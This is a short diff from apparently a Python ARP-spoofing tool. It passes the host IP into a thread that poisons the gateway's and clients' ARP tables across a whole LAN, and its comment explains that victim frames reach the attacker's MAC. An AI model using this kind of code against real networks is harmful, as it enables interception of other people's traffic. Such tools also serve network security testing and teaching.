@@ -208,7 +208,7 @@ def _run_whole_lan(ip, gw, devices, args, cidr):
     stop = threading.Event()
     th = threading.Thread(target=arpspoof.run_arpspoof,
                           args=(gw, gw_mac, clients, attacker_mac,
-                                args.seconds, stop, args.iface), daemon=True)
+                                args.seconds, stop, args.iface, ip), daemon=True)
     th.start()
     # The victim's frames are unicast to OUR MAC (it thinks we're the gateway),
     # so we do NOT need promiscuous mode. On Windows Wi-Fi, promiscuous mode is
